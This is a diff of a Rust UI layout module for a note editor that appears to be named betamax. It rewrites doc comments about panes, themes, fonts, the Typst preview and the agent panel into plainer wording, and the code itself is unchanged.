@@ -1,4 +1,5 @@
-//! Layout of editor panes, panels and overlays in the GPU scene.
+//! Lays out editor panes, panels and overlays into the GPU scene. [`Ui`] holds
+//! the layout state, and [`Theme`] holds the colours.
 
 use std::{
     collections::HashMap,
@@ -33,8 +34,8 @@ use crate::{
 
 mod terminal;
 
-/// The bundled monospace face, in every weight and in italic. Characters it
-/// lacks are filled in from system fonts.
+/// Bundled monospace family, in every weight and in italic. System fonts supply
+/// characters that it lacks.
 pub const FONT_FAMILY: &str = betamax_fonts::JETBRAINS_MONO_FAMILY;
 
 /// Width of one character of the bundled font, as a fraction of its size.
@@ -42,7 +43,8 @@ const ADVANCE_EM: f32 = 0.6;
 
 static ICONS: OnceLock<Option<String>> = OnceLock::new();
 
-/// Prefer cell-width Nerd Fonts and symbol-only faces for icons.
+/// Returns the font family for icons, with cell-width Nerd Fonts and
+/// symbol-only faces first.
 fn icon_family(fonts: &FontSystem) -> Option<String> {
     if cfg!(test) {
         return None;
@@ -66,7 +68,8 @@ fn icon_font() -> Option<&'static str> {
     ICONS.get().and_then(|family| family.as_deref())
 }
 
-/// Nerd Font glyphs occupy Unicode private-use ranges.
+/// Returns true if `c` is in a Unicode private-use range, where Nerd Font
+/// glyphs are.
 fn is_icon(c: char) -> bool {
     matches!(c as u32, 0xE000..=0xF8FF | 0xF0000..=0xFFFFD)
 }
@@ -142,7 +145,8 @@ fn iconed(icon: Icon) -> String {
     }
 }
 
-/// Snap the advance to whole pixels to keep glyphs sharp.
+/// Returns the font size that snaps the character advance to whole pixels, for
+/// sharp glyphs.
 fn snapped(px: f32, advance_em: f32) -> f32 {
     (px * advance_em).round().max(1.0) / advance_em
 }
@@ -150,7 +154,7 @@ fn snapped(px: f32, advance_em: f32) -> f32 {
 /// Maximum wrapped line width in characters.
 const MAX_COLUMNS: f32 = 88.0;
 
-/// Hide the inactive pane below this width in pixels.
+/// Pane width, in pixels, below which the inactive pane is hidden.
 const NARROWEST_PANE: f32 = 240.0;
 
 #[derive(Debug, Clone, Copy)]
@@ -164,11 +168,11 @@ struct Typing {
 /// Invisible placeholder with the UTF-8 byte length of a nonbreaking space.
 const ROOM: char = '\u{b5}';
 
-/// The size math is typeset at, in points. Only its ratio to the pixels it
-/// is drawn with matters.
+/// Size at which math is typeset, in points. Only its ratio to the pixels of
+/// the frame matters.
 const MATH_PT: f32 = 11.0;
 
-/// Scale math relative to the surrounding font.
+/// Size of math relative to the font of the text around it.
 const MATH_SCALE: f32 = 1.15;
 
 pub struct Theme {
@@ -225,8 +229,8 @@ impl Theme {
             call: Rgba::rgb(126, 178, 250),
             number: Rgba::rgb(240, 190, 120),
             comment: Rgba::rgb(118, 122, 130),
-            // Solid rather than translucent: blending happens in linear
-            // light, where a faint white wash comes out far too bright.
+            // Use solid colours: blends in linear light make a faint white
+            // overlay far too bright.
             cursor: Rgba::rgb(88, 96, 114),
             selection: Rgba::rgb(46, 62, 92),
             search_match: Rgba::rgb(92, 76, 36),
@@ -252,7 +256,7 @@ impl Theme {
         }
     }
 
-    /// The colours for light surroundings: dark text on pale paper.
+    /// Returns the colours for a light theme: dark text on pale paper.
     pub fn light() -> Self {
         Theme {
             background: Rgba::rgb(250, 249, 246),
@@ -296,9 +300,9 @@ impl Theme {
         }
     }
 
-    /// The colours a vault has chosen: one of the sets that come with the
-    /// program, with whatever the vault's own theme says in place of it.
-    /// What is written for a colour and is not one is passed over.
+    /// Returns the theme of a vault: the `dark` or `light` set, with the vault
+    /// colours in place of the defaults. Skips a value that is not a valid
+    /// colour.
     pub fn of(colours: &Colours) -> Self {
         let mut theme = match colours.light {
             true => Theme::light(),
@@ -385,7 +389,7 @@ fn mixed(from: Rgba, to: Rgba, way: f32) -> Rgba {
     Rgba::rgb(part(from.0, to.0), part(from.1, to.1), part(from.2, to.2))
 }
 
-/// A colour as it is written in a theme: `#rrggbb`, or `#rgb`.
+/// Parses a theme colour: `#rrggbb` or `#rgb`.
 fn colour(written: &str) -> Option<Rgba> {
     let digits = written.trim().strip_prefix('#')?;
     let part = |from: usize, len: usize| {
@@ -402,22 +406,20 @@ fn colour(written: &str) -> Option<Rgba> {
 }
 
 struct Said {
-    /// What it was laid out from: how much had been said, the room, and
-    /// how many pictures had been made.
+    /// Layout inputs: the amount of text, the room and the picture count.
     key: (u64, u32, u32, u64),
     buffer: Buffer,
     tall: f32,
-    /// What is drawn behind each line.
+    /// Items drawn behind each line.
     marks: Vec<Mark>,
-    /// The typeset pieces in it: the line each is on, the bytes of the line
-    /// left for it (none for one with a line to itself), and its picture.
+    /// Typeset pieces: the line, the line bytes left for the piece or `None`
+    /// for a whole line, and the picture.
     pictures: Vec<(usize, Option<Range<usize>>, Arc<Picture>)>,
     placed: Placed,
 }
 
-/// A page of a Typst note's preview as it was laid out: which page it is,
-/// where in the window its top left corner is, how many pixels a point of
-/// it is drawn as, and the part of the window it is seen in.
+/// A laid-out page of a Typst preview: page number, top-left window position,
+/// pixels per point and visible area.
 #[derive(Debug, Clone, Copy, PartialEq)]
 struct PagePlace {
     page: usize,
@@ -437,12 +439,11 @@ enum Mark {
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum Target {
     Text(usize),
-    /// The checkbox of the task on the line that holds this position.
+    /// Task checkbox on the line that contains this position.
     Checkbox(usize),
     OtherPane,
-    /// A place on a page of a Typst note's preview: which page, counting
-    /// from nothing, and how far across it and down it, in thousandths of
-    /// a point of the page.
+    /// Point on a Typst preview page: zero-based page number, and x and y in
+    /// thousandths of a point.
     Page(usize, i32, i32),
     /// A heading in the side panel, by its line.
     Heading(usize),
@@ -456,14 +457,13 @@ pub enum Target {
     Menu,
     Tab(usize),
     Row(usize),
-    /// A button on a row of the list: the row, and which of its buttons.
+    /// Button on a list row: row index and button index.
     RowButton(usize, usize),
     MenuEntry(usize),
-    /// Somewhere on a list or menu that does nothing in itself; a click
-    /// there is not a click away from it.
+    /// Inactive area of a list or menu. A click there is not a click away.
     Inside,
     Setting(usize),
-    /// A part of what changes a row of that page: the row, and which part.
+    /// Control part of a settings row: row index and part index.
     SettingPart(usize, usize),
     Window(Frame),
 }
@@ -491,8 +491,8 @@ enum FrameGlyph {
     Gear,
 }
 
-/// Draw the mark of one of the window's buttons: `size` pixels each way,
-/// in lines `stroke` pixels thick.
+/// Returns the icon of a window button, `size` pixels square, with lines
+/// `stroke` pixels wide.
 fn frame_glyph(glyph: FrameGlyph, size: u32, stroke: u32, ink: Rgba) -> Picture {
     let (whole, thick) = (size as f32, stroke as f32);
     let outline = |x: f32, y: f32, [left, top, right, bottom]: [f32; 4]| {
@@ -519,9 +519,8 @@ fn frame_glyph(glyph: FrameGlyph, size: u32, stroke: u32, ink: Rgba) -> Picture 
             (x - y).abs() <= half || (x + y - whole).abs() <= half
         }
         FrameGlyph::Gear => {
-            // A wheel with a hole in the middle and eight teeth round it:
-            // further out where a tooth is, and each tooth as wide as the
-            // gap beside it.
+            // A gear: a ring with a centre hole and eight teeth, each tooth as
+            // wide as the gap beside it.
             let (across, down) = (x - whole / 2.0, y - whole / 2.0);
             let out = (across * across + down * down).sqrt();
             let turn = down.atan2(across) / std::f32::consts::TAU * 8.0;
@@ -533,7 +532,7 @@ fn frame_glyph(glyph: FrameGlyph, size: u32, stroke: u32, ink: Rgba) -> Picture 
             out <= rim && out >= whole * 0.17
         }
     };
-    // Each pixel is as opaque as the part of it the mark covers.
+    // Pixel opacity equals the fraction of the pixel that the mark covers.
     const SAMPLES: u32 = 4;
     let mut rgba = Vec::with_capacity((size * size * 4) as usize);
     for row in 0..size {
@@ -572,8 +571,8 @@ fn meet(one: Rect, other: Rect) -> Rect {
     ]
 }
 
-/// The part of a rectangle that is inside another, as something to fill
-/// (with a colour yet to be said); nothing, if none of it is.
+/// Returns the part of `rect` inside `within` as a quad with a placeholder
+/// colour, or `None` if empty.
 fn clipped_quad(rect: Rect, within: Rect) -> Option<Quad> {
     let [left, top, right, bottom] = meet(rect, within);
     (right > left && bottom > top).then_some(Quad {
@@ -588,27 +587,27 @@ fn clipped_quad(rect: Rect, within: Rect) -> Option<Quad> {
 /// A rectangle on screen: left, top, right, bottom.
 type Rect = [f32; 4];
 
-/// A row of the body: how it is displayed, and what is laid out for it.
+/// A body row: its display form and its layout line.
 type Row = (markdown::Line, BufferLine);
 
 enum SideRow {
-    /// The name of a section, and how many things are in it.
+    /// Section header: name and item count.
     Header(&'static str, usize),
     Item {
         text: String,
         color: Rgba,
         target: Option<Target>,
-        /// The one that is where the reader is now: the note being shown,
-        /// the heading the cursor is under.
+        /// True for the current item: the shown note, or the heading of the
+        /// cursor section.
         current: bool,
-        /// A colour to back the text with, as a label has.
+        /// Background colour of the text, as on a label.
         chip: Option<Rgba>,
     },
     Gap,
 }
 
-/// What `body` was last built from; if none of it changed, the laid-out text
-/// is reused.
+/// Inputs of the last `body` build. If none changes, the laid-out text is
+/// reused.
 #[derive(PartialEq)]
 struct BodyKey {
     path: String,
@@ -618,96 +617,93 @@ struct BodyKey {
     width: u32,
     scale: u32,
     rendered: bool,
-    /// Where in its line the cursor is, when that line may hold a piece
-    /// (math, a picture) that the cursor can be in or out of.
+    /// Cursor offset in its line, if the line can contain math or a picture
+    /// that the cursor can enter.
     inline: Option<usize>,
-    /// Where the text starts, across the window: what is beside it moves
+    /// Horizontal start of the text in the window. Items beside the text move
     /// with it.
     left: u32,
     cursor_line: usize,
     math: MathSyntax,
     numbers: Numbers,
-    /// How many pictures had been made: a new one may belong in the text.
+    /// Picture count at build time. A new picture can belong in the text.
     pictures: u64,
-    /// Which showing of what code printed this was built with.
+    /// Version of the code output used for this build.
     outputs: u64,
-    /// And which sayings of how tall its pages are.
+    /// Version of the page height reports used for this build.
     pages: u64,
 }
 
-/// Room made in the text, under a piece that is being edited, for the
-/// picture of that piece: while the cursor is in it the piece itself is
-/// shown as written.
+/// Space under an edited piece for its picture. While the cursor is in the
+/// piece, the piece shows as written.
 struct Room {
-    /// The row of the body that is the room. It is not a line of the note.
+    /// Body row of the room, which is not a line of the note.
     row: usize,
     picture: Option<Arc<Picture>>,
-    /// Why there is no picture, laid out to say so, and where it goes.
+    /// Laid-out reason why there is no picture, and its position.
     message: Option<(Buffer, Placed)>,
-    /// Math standing on its own goes in the middle of the column.
+    /// True to centre math that is alone on its line.
     centred: bool,
 }
 
-/// Where a piece of overlay text goes.
+/// Position and clip of a piece of overlay text.
 struct Placed {
     x: f32,
     y: f32,
     clip: [f32; 4],
 }
 
-/// A note as one pane of the window shows it: where the view is in it, its
-/// text laid out, and where that is in the window. A window has one, or
-/// two side by side.
+/// A note as one pane shows it: view position, laid-out text and window
+/// position. A window has one pane, or two side by side.
 struct Pane {
-    /// The pane's own stretch of the window, from its left edge to its
-    /// right: all of the note's room, or half of it.
+    /// Horizontal extent of the pane: all of the note area, or half of it.
     left: f32,
     right: f32,
-    /// First document line on screen, for the tab being shown.
+    /// First document line on screen, for the shown tab.
     top_line: usize,
-    /// How much of that line is above the top of the text, in pixels: the
-    /// view is not held to whole lines, which with a picture in the note
-    /// would be a long way to move at once. And the note it is so for.
+    /// Part of that line above the text top, in pixels, for the note in
+    /// `lift_of`. The view does not move by whole lines, because a picture line
+    /// is tall.
     lift: f32,
     lift_of: String,
-    /// How far the wheel has still to move the view, in pixels down.
+    /// Distance that the wheel still moves the view, in pixels down.
     wheel: f32,
-    /// Cursor and revision at the last manual scroll. Resume following on a change to either.
+    /// Cursor and revision at the last manual scroll. A change to either makes
+    /// the view follow the cursor again.
     adrift: Option<(usize, u64)>,
     /// Revision and anchor of the inactive pane's first visible line.
     held: Option<(u64, Anchor)>,
     body: Buffer,
     body_key: Option<BodyKey>,
-    /// How each line in `body` is displayed, in the same order.
+    /// Display form of each line in `body`, in the same order.
     lines: Vec<markdown::Line>,
-    /// The block state at `top_line`, so that scrolling within a long note
-    /// does not re-read everything above.
+    /// Block state at `top_line`, so a scroll in a long note does not reread
+    /// the text above.
     block_at_top: Option<(String, u64, usize, Block)>,
-    /// The character the cursor is on, laid out again in the colour of
-    /// text: under a block cursor a dim character (markup, say) could not
-    /// be made out.
+    /// Character under the cursor, laid out again in the text colour. Under a
+    /// block cursor, a dim character is not readable.
     cursor_glyph: Option<(Buffer, Placed)>,
-    /// The numbers of the lines on screen, each laid out, with where it
-    /// goes from the top of the text and from its left edge (to the left
-    /// of it).
+    /// Laid-out line numbers on screen, each with its offset down from the text
+    /// top and left of the text edge.
     gutter: Vec<(Buffer, f32, f32)>,
-    /// How the note being shown writes its math, and where in the vault it
-    /// is.
+    /// Math syntax of the shown note. `folder` is the folder of the note in the
+    /// vault.
     math: MathSyntax,
     folder: String,
-    /// Room made under the piece the cursor is in, for the picture of it.
+    /// Space under the piece at the cursor, for its picture.
     room: Option<Room>,
-    /// The rows of the body that are not lines of the note, in order: the
-    /// room, and what code printed that is shown without being in the note.
+    /// Body rows that are not note lines, in order: the room and code output
+    /// that is not in the note.
     extras: Vec<usize>,
-    /// Those of them that are the rooms of pages of output: the row, the
-    /// page (its path in the vault), and which run made it.
+    /// Rows among `extras` that hold pages of output: row, page path in the
+    /// vault, and the run that made it.
     pages: Vec<(usize, String, u64)>,
-    /// Which pane this is: the left one or the only one, or the right one.
+    /// Pane side: the left or only pane, or the right pane.
     side: usize,
-    /// Keep the old preview during rendering. The key is the note, opening line and source offset.
+    /// Old preview to keep during a render, keyed by note, start line and
+    /// source offset.
     last_preview: Option<((String, usize, usize), Arc<Picture>)>,
-    /// Where the text starts across the window, and how wide it is.
+    /// Horizontal start of the text in the window, and the text width.
     body_left: f32,
     text_width: f32,
 }
@@ -741,7 +737,7 @@ impl Pane {
         }
     }
 
-    /// Forget what was kept of a vault that is no longer the one shown.
+    /// Clears the cached state of a vault that is no longer shown.
     fn forget(&mut self) {
         self.body_key = None;
         self.block_at_top = None;
@@ -755,153 +751,142 @@ impl Pane {
 
 pub struct Ui {
     theme: Theme,
-    /// What the vault has said of the colours, which `theme` was made from.
+    /// Vault colours from which `theme` is made.
     colours: Colours,
     scale: f32,
     width: f32,
     height: f32,
-    /// The note as the pane with the keys shows it: the only pane, unless
-    /// the window is split in two. While a frame is being laid out it is
-    /// the pane being laid out, whichever that is: what lays a pane out
-    /// works on this one, and the two change places for the other's turn.
+    /// The pane with the keys: the only pane, unless the window is split.
+    /// During layout it is the pane in progress, and the two panes swap for the
+    /// turn of the other.
     pane: Pane,
-    /// The pane that has not got the keys, where the window is split in
-    /// two and has room for both.
+    /// The pane without the keys, if the window is split and has room for both.
     other: Option<Pane>,
-    /// Whether the pane with the keys was the right-hand one when a frame
-    /// was last laid out, if there were two.
+    /// True if the pane with the keys was on the right at the last layout, if
+    /// there were two panes.
     keys_right: Option<bool>,
-    /// Whether frames follow one another, so that the view can glide to
-    /// where it is going: a window's do, a frame drawn once has no next.
+    /// True if frames come in sequence, so the view can move smoothly. A single
+    /// drawn frame has no next frame.
     animated: bool,
-    /// Whether the view has further to go, and so wants another frame.
+    /// True if the view has more distance to move and needs another frame.
     gliding: bool,
-    /// When the last frame was laid out.
+    /// Time of the last layout.
     last_frame: Option<Instant>,
     tabs: Buffer,
     status_left: Buffer,
     status_right: Buffer,
     side: Buffer,
-    /// The buttons along the top of the side panel.
+    /// Buttons along the top of the side panel.
     side_tools: Buffer,
-    /// How far down the side panel is scrolled, and how tall what is in it
-    /// is.
+    /// Scroll offset of the side panel, in pixels down, and the height of its
+    /// content.
     side_scroll: f32,
     side_content: f32,
-    /// Where the list in the side panel starts, down the window.
+    /// Vertical position where the side panel list starts.
     side_list_top: f32,
-    /// What can be clicked outside the note's text: tabs, buttons, the rows
-    /// of the side panel. Later ones are on top.
+    /// Click targets outside the note text: tabs, buttons and side panel rows.
+    /// Later targets are on top.
     chrome_targets: Vec<(Rect, Target)>,
-    /// What can be clicked on the menu or list that is up, and the frame of
-    /// it: a click inside the frame is not a click away.
+    /// Click targets on the open menu or list, and its frame. A click inside
+    /// the frame is not a click away.
     overlay_targets: Vec<(Rect, Target)>,
     overlay_frame: Option<Rect>,
-    /// Whether the menu or list that is up has every click while it is up.
-    /// The page of settings does not: what is around it can be clicked.
+    /// True if the open menu or list receives all clicks. False for the
+    /// settings page, because the area around it accepts clicks.
     overlay_modal: bool,
-    /// The bar across the top as the window's own, where the window draws
-    /// that itself: how the window is, the buttons, and the bar it is moved
-    /// by; and the marks on the buttons, once drawn.
+    /// Title bar state when the window draws its own bar: window state,
+    /// buttons, drag bar and button icons.
     chrome: Option<Chrome>,
     window_targets: Vec<(Rect, Target)>,
     title_bar: Option<Rect>,
     frame_glyphs: HashMap<(FrameGlyph, u32, Rgba), Arc<Picture>>,
-    /// Where the tabs start and how far they may reach, across the window.
+    /// Horizontal start of the tabs and their right limit.
     tabs_x: f32,
     tabs_right: f32,
-    /// How far down the page of settings is scrolled.
+    /// Scroll offset of the settings page, in pixels down.
     page_scroll: f32,
-    /// The first row shown of a list that is up.
+    /// First visible row of the open list.
     list_first: usize,
-    /// How wide characters that are not the note's typeface's own have
-    /// been found to be, as a part of the size they are set at; and the
-    /// typeface they were found so beside.
+    /// Widths of characters that the note font lacks, as a fraction of the font
+    /// size. `wides_font` is the font for these widths.
     wides: HashMap<char, f32>,
     wides_font: String,
-    /// What an input method is in the middle of composing: not typed yet,
-    /// and shown where it will be.
+    /// Input method composition text, not yet typed, shown at its future
+    /// position.
     preedit: String,
-    /// Where in the window what is typed goes, as of the last layout.
+    /// Window position of typed text, as of the last layout.
     typing_at: Option<Typing>,
     ime_quads: Vec<Quad>,
     ime_text: Vec<(Buffer, Placed)>,
-    /// Where the pointer is, for showing what it is over.
+    /// Pointer position, for the hover state.
     pointer: (f32, f32),
-    /// The typeface the note is set in and the size of its text (before the
-    /// display's scaling), and how wide a space is in it as a part of its
-    /// size.
+    /// Note font family and text size before display scale. `advance_em` is the
+    /// space width as a fraction of the size.
     font: String,
     font_size: f32,
     advance_em: f32,
     quads: Vec<Quad>,
-    /// Rectangles of the note that go over what is selected rather than
-    /// under it: the boxes of tasks, which a selection would hide.
+    /// Note rectangles drawn above the selection, so it does not hide the task
+    /// boxes.
     late_quads: Vec<Quad>,
-    /// Which of those have rounded corners: see [`Layer::rounds`]. Each of
-    /// the three lists of rectangles has such a list beside it.
+    /// Round-corner entries for `quads`: see [`Layer::rounds`]. Each of the
+    /// three rectangle lists has such a list.
     rounds: Vec<(usize, f32)>,
     float_rounds: Vec<(usize, f32)>,
     overlay_rounds: Vec<(usize, f32)>,
     /// Typeset pieces of the note, and pages of a preview.
     images: Vec<Image>,
-    /// The marks on the window's own buttons, and the gear that is the way
-    /// into the settings: drawn over the bars they are on.
+    /// Icons on the window buttons and the settings gear, drawn over their
+    /// bars.
     chrome_images: Vec<Image>,
-    /// The menu or picker: its rectangles, and its text with positions.
+    /// Rectangles, images and positioned text of the menu or picker.
     overlay_quads: Vec<Quad>,
     overlay_images: Vec<Image>,
     overlay_text: Vec<(Buffer, Placed)>,
-    /// A change of view asked for by a command, applied at the next layout;
-    /// and how far a command has asked the view to move, in pixels down.
-    /// Both are asked of the pane that has the keys when it is laid out.
+    /// View change that a command requests, for the pane with the keys at the
+    /// next layout. `pending_lines` is a requested scroll in pixels down.
     pending_scroll: Option<Scroll>,
     pending_lines: f32,
     numbers: Numbers,
-    /// How many words the note has, for the note and revision counted.
+    /// Word count of the note, with the note path and revision counted.
     counted: Option<(String, u64, usize)>,
     running: Option<String>,
     renderer: Renderer,
-    /// How far above and below the baseline body text reaches, and the font
-    /// size that was measured at.
+    /// Ascent and descent of body text, and the font size of the measure.
     edges: Option<(f32, f32, f32)>,
-    /// The panel of the conversation with an agent: where it is across the
-    /// window, how far back its conversation is scrolled, and its text.
+    /// Agent panel: horizontal position, width, scroll offset back in the
+    /// conversation, and text.
     agent_left: f32,
     agent_width: f32,
     agent_scroll: f32,
     agent_text: Vec<(Buffer, Placed)>,
-    /// What has been said, laid out: kept from one frame to the next, and
-    /// made again only when the conversation or the room for it changes.
+    /// Laid-out conversation, kept between frames and rebuilt only when the
+    /// conversation or its room changes.
     agent_said: Option<Said>,
     terminal: terminal::Pane,
-    /// Pages of output shown in the note: how tall each has said it is, in
-    /// its own pixels, by the page and the pane it is in; a number that
-    /// changes when any of that does; what the last layout has to say of
-    /// them to what shows them; and whether one of them has the keys.
+    /// Reported height of each page of output, in page pixels, keyed by page
+    /// and pane.
     page_heights: HashMap<(String, usize), f32>,
     pages_version: u64,
     pages: web::Frame,
     in_output: bool,
-    /// What floats over the note: the picture of the piece being edited, and
-    /// what the preview has to say. Rectangles, pictures, text.
+    /// Items above the note: the picture of the edited piece and preview
+    /// messages.
     float_quads: Vec<Quad>,
     float_images: Vec<Image>,
     float_text: Vec<(Buffer, Placed)>,
-    /// The preview of a Typst note: how far it is scrolled, which note and
-    /// which place of the cursor that was for, and the last picture shown of
-    /// each page, to show until a newer one is made.
+    /// Scroll offset of the Typst preview. The last picture of each page stays
+    /// visible until a newer one exists.
     preview_scroll: f32,
     preview_path: String,
     preview_followed: Option<(usize, i32)>,
     preview_pages: HashMap<usize, Arc<Picture>>,
-    /// Where each page of it was last laid out, for finding what a click
-    /// is on.
+    /// Last layout position of each preview page, for hit tests.
     preview_places: Vec<PagePlace>,
-    /// Where the cursor was put by a click on a page: while it is still
-    /// there, the pages are not moved to follow it.
+    /// Cursor position set by a click on a page. While the cursor stays there,
+    /// the pages do not follow it.
     preview_held: Option<usize>,
-    // Geometry from the last layout, for hit-testing and scrolling.
+    // Geometry from the last layout, for hit tests and scrolls.
     preview_left: f32,
     preview_width: f32,
     tab_bar_height: f32,
@@ -1029,8 +1014,8 @@ impl Ui {
         }
     }
 
-    /// Whether the colours are dark on light: such a theme is drawn in
-    /// another way than a dark one (see `gfx::target_format`).
+    /// Returns true if the background is light. A light theme uses another
+    /// surface format: see `gfx::target_format`.
     pub fn is_light(&self) -> bool {
         let Rgba(red, green, blue, _) = self.theme.background;
         (red as u32 * 299 + green as u32 * 587 + blue as u32 * 114) / 1000 > 140
@@ -1045,16 +1030,15 @@ impl Ui {
 
     pub fn scroll(&mut self, scroll: Scroll) {
         match scroll {
-            // By so many lines of text, as the wheel does it; and as with
-            // the wheel, what is asked for twice before a frame is drawn
-            // is gone twice as far.
+            // Line scrolls add up like wheel scrolls, so two requests before a
+            // frame scroll twice as far.
             Scroll::Lines(delta) => self.pending_lines += delta as f32 * self.line_px(),
             _ => self.pending_scroll = Some(scroll),
         }
     }
 
-    /// Say whether frames follow one another, as a window's do: the view
-    /// can then glide to where it is going, a part of the way each frame.
+    /// Sets whether frames come in sequence, as in a window. If true, the view
+    /// moves part of the way each frame.
     pub fn set_animated(&mut self, animated: bool) {
         self.animated = animated;
     }
@@ -1063,7 +1047,7 @@ impl Ui {
         self.gliding
     }
 
-    /// Reset vault-relative caches and the renderer when switching vaults.
+    /// Resets the vault caches and replaces the renderer after a vault change.
     pub fn new_vault(&mut self, renderer: Renderer) {
         self.renderer = renderer;
         self.pane.forget();
@@ -1079,14 +1063,14 @@ impl Ui {
         self.agent_said = None;
     }
 
-    /// Where down the window the first line laid out starts: at the top of
-    /// the text, or above it by as much of the line as is scrolled past.
+    /// Returns the vertical start of the first laid-out line: the text top,
+    /// minus the scrolled part of that line.
     fn text_top(&self) -> f32 {
         (self.body_top - self.pane.lift).round()
     }
 
-    /// How long it has been since the last frame, in seconds. A frame after
-    /// a pause is the first of whatever it starts, not a long one.
+    /// Returns the time since the last frame, in seconds. After a pause of 0.1
+    /// s or more, returns the time of one 60 Hz frame.
     fn frame_time(&mut self) -> f32 {
         let now = Instant::now();
         let since = self.last_frame.replace(now);
@@ -1125,7 +1109,7 @@ impl Ui {
         Look::new([r, g, b], MATH_PT, self.font_px() * MATH_SCALE / MATH_PT)
     }
 
-    /// What to ask the renderer for, for a piece of the note being shown.
+    /// Returns the renderer request for a typeset piece of the shown note.
     fn piece(&self, typeset: &Typeset) -> Piece {
         match typeset {
             Typeset::Math(source) => Piece::Math {
@@ -1147,14 +1131,13 @@ impl Ui {
             },
             Typeset::Image(path) => {
                 let per_pt = self.look().pixels_per_pt();
-                // No taller than most of the window, in steps, so that a
-                // window being resized does not ask for it over and over.
+                // Limit the height to 80% of the window in 50-pixel steps, so a
+                // resize does not repeat the request.
                 let tallest = ((self.body_height * 0.8 / 50.0).floor() * 50.0).max(100.0);
                 Piece::Image {
                     path: path.clone(),
                     folder: self.pane.folder.clone(),
-                    // One of its pixels to one of the screen's, at the
-                    // window's scale.
+                    // One picture pixel per screen pixel, at the window scale.
                     scale: (self.scale / per_pt * 1000.0).round() as u32,
                     widest_pt: (self.pane.text_width / per_pt).floor().max(8.0) as u32,
                     tallest_pt: (tallest / per_pt).floor() as u32,
@@ -1168,10 +1151,8 @@ impl Ui {
             Outcome::Picture(picture) => picture,
             Outcome::Failed(_) | Outcome::Fetching(_) => return None,
         };
-        // Math that is wider than the text is asked for again, to fit: all
-        // of a long formula is shown, smaller, rather than as much of it as
-        // there is room for. (Until that has been made, the wide one is
-        // shown as far as it goes.)
+        // Request wide math again, fitted to the text, so the whole formula
+        // shows at a smaller size.
         let math = matches!(typeset, Typeset::Math(_) | Typeset::Display(_));
         if math && picture.width as f32 > self.pane.text_width {
             let within = Piece::Within {
@@ -1185,17 +1166,15 @@ impl Ui {
         Some(picture)
     }
 
-    /// How wide a piece that is fitted to the text may be, in points: in
-    /// steps, so that a window being made wider or narrower does not ask
-    /// for every long formula again at each pixel of the way.
+    /// Returns the maximum width of a fitted piece, in points, in 8-point
+    /// steps. Steps prevent a new request for each pixel of a resize.
     fn widest_pt(&self) -> u32 {
         let points = self.pane.text_width / self.look().pixels_per_pt();
         (((points - 1.0) / 8.0).floor() * 8.0).max(16.0) as u32
     }
 
-    /// How wide a character is as the note sets it, as a part of the size
-    /// it is set at. (A character the note's typeface has not got comes
-    /// from another, and is as wide as that one makes it.)
+    /// Returns the width of `c` in the note font, as a fraction of the font
+    /// size. A character that the note font lacks uses its fallback width.
     fn wide_of(&mut self, fonts: &mut FontSystem, c: char) -> f32 {
         if self.wides_font != self.font {
             self.wides.clear();
@@ -1220,8 +1199,8 @@ impl Ui {
         wide
     }
 
-    /// How far body text reaches above and below its baseline. Measuring
-    /// also finds how wide a space is in the note's typeface.
+    /// Returns the ascent and descent of body text. The measurement also sets
+    /// the space width of the note font.
     fn text_edges(&mut self, fonts: &mut FontSystem) -> (f32, f32) {
         let font_px = self.font_px();
         if let Some((size, ascent, descent)) = self.edges
@@ -1254,53 +1233,51 @@ impl Ui {
         (ascent, descent)
     }
 
-    /// Whether a point across the window is over the side panel.
+    /// Returns true if `x` is over the side panel.
     pub fn over_side(&self, x: f32) -> bool {
         (0.0..self.side_width).contains(&x)
     }
 
-    /// Scroll the side panel by lines of text.
+    /// Scrolls the side panel by `lines` lines of text.
     pub fn scroll_side(&mut self, lines: f32) {
-        // Held within what there is at the next layout.
+        // The next layout clamps the offset to the content.
         self.side_scroll = (self.side_scroll + lines * self.small_line_px()).max(0.0);
     }
 
-    /// Say what an input method is composing, to be shown where it will go
-    /// when it is typed. Nothing, when it is composing nothing.
+    /// Sets the input method composition text, shown at its future position. An
+    /// empty text means no composition.
     pub fn set_preedit(&mut self, text: &str) {
         self.preedit = text.to_owned();
     }
 
-    /// Where in the window what is typed goes, as of the last layout: how
-    /// far across, how far down, and how tall the line is there. It is
-    /// where an input method puts what it offers.
+    /// Returns the text input position at the last layout: x, y and line
+    /// height. The input method shows its candidates there.
     pub fn typing_at(&self) -> Option<(f32, f32, f32)> {
         self.typing_at.map(|at| (at.x, at.y, at.tall))
     }
 
-    /// Scroll a list that is up, or the settings, by rows.
+    /// Scrolls the open list, or the settings, by `rows` rows.
     pub fn scroll_list(&mut self, rows: isize) {
-        // (Both are held within what there is at the next layout.)
+        // The next layout clamps both offsets to the content.
         self.list_first = self.list_first.saturating_add_signed(rows);
         let row = (self.small_line_px() + 12.0 * self.scale).round();
         self.page_scroll = (self.page_scroll + rows as f32 * row).max(0.0);
     }
 
-    /// Say where the pointer is. Returns what it is over now, so that the
-    /// caller can tell when that has changed.
+    /// Stores the pointer position and returns the target under it, so the
+    /// caller can detect a change.
     pub fn point(&mut self, x: f32, y: f32, rope: &Rope) -> Option<Target> {
         self.pointer = (x, y);
         self.hit(x, y, rope)
     }
 
-    /// Whether the pointer is in a rectangle.
+    /// Returns true if the pointer is in `rect`.
     fn pointed(&self, rect: &Rect) -> bool {
         let (x, y) = self.pointer;
         x >= rect[0] && x < rect[2] && y >= rect[1] && y < rect[3]
     }
 
-    /// The part of the window the note's text may draw into: the pane's
-    /// own stretch of it.
+    /// Returns the clip area of the note text: the area of the pane.
     fn body_clip(&self) -> [f32; 4] {
         [
             self.pane.left,
@@ -1310,35 +1287,32 @@ impl Ui {
         ]
     }
 
-    /// Whether a point across the window is over the conversation with an
-    /// agent.
+    /// Returns true if `x` is over the agent conversation.
     pub fn over_agent(&self, x: f32) -> bool {
         self.agent_width > 0.0 && x >= self.agent_left
     }
 
-    /// Scroll the conversation by lines of text: back to what was said
-    /// earlier, or on to the latest.
+    /// Scrolls the conversation by `lines` lines: negative values go back to
+    /// earlier text.
     pub fn scroll_agent(&mut self, lines: f32) {
-        // Held within what there is at the next layout.
+        // The next layout clamps the offset to the content.
         let by = lines * self.small_line_px();
         self.agent_scroll = (self.agent_scroll - by).max(0.0);
     }
 
-    /// Whether a point across the window is over the preview of a Typst
-    /// note.
+    /// Returns true if `x` is over the Typst preview.
     pub fn over_preview(&self, x: f32) -> bool {
         self.preview_width > 0.0 && x >= self.preview_left
     }
 
-    /// Scroll the preview by lines of text.
+    /// Scrolls the preview by `lines` lines of text.
     pub fn scroll_preview(&mut self, lines: f32) {
